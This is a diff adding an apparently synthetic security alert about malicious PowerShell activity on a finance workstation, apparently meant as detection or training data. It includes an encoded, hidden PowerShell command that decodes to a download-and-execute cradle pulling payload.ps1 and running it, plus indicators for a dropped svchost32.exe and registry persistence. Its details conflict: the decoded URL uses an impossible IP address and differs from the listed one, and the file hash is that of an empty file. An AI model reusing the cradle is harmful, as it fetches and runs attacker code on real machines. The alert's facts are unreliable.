@@ -1,0 +1,22 @@
+[Alert] Suspicious activity detected on host FINANCE-WS-07 (10.20.30.45) by user sara.ali
+
+Timestamp: 2026-12-04 09:17:22 UTC
+
+Process: powershell.exe
+CommandLine: powershell.exe -NoP -NonI -W Hidden -Exec Bypass -EncodedCommand JABjAGwAaQBlAG4AdAAgAD0AIABOAGUAdwAtAE8AYgBqAGUAYwB0ACAAUwB5AHMAdABlAG0ALgBOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ADsAJABjAGwAaQBlAG4AdAAuAEQAbwB3AG4AbABvAGEAZABTAHQAcgBpAG4AZwAoACcAaAB0AHQAcAA6AC8ALwAxADAALgAyADAALgAzADAAMAAuADEAMQAvAHAAYQB5AGwAbwBhAGQALgBwAHMAMQAnACkAIAB8ACAASQBFAFgA
+
+Network connections:
+- Destination IP: 185.220.101.47 (Tor exit node)
+- Destination Domain: update-service-cdn.net
+- URL: http://update-service-cdn.net/payload.ps1
+
+File created:
+- C:\Users\sara.ali\AppData\Local\Temp\svchost32.exe
+- SHA256: e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855
+
+Scheduled Task created: "WindowsUpdateHelper"
+Persistence via Registry: HKCU\Software\Microsoft\Windows\CurrentVersion\Run\Updater
+
+Additional indicators:
+- Email: support@update-service-cdn.net
+- Another IP: 45.33.32.156
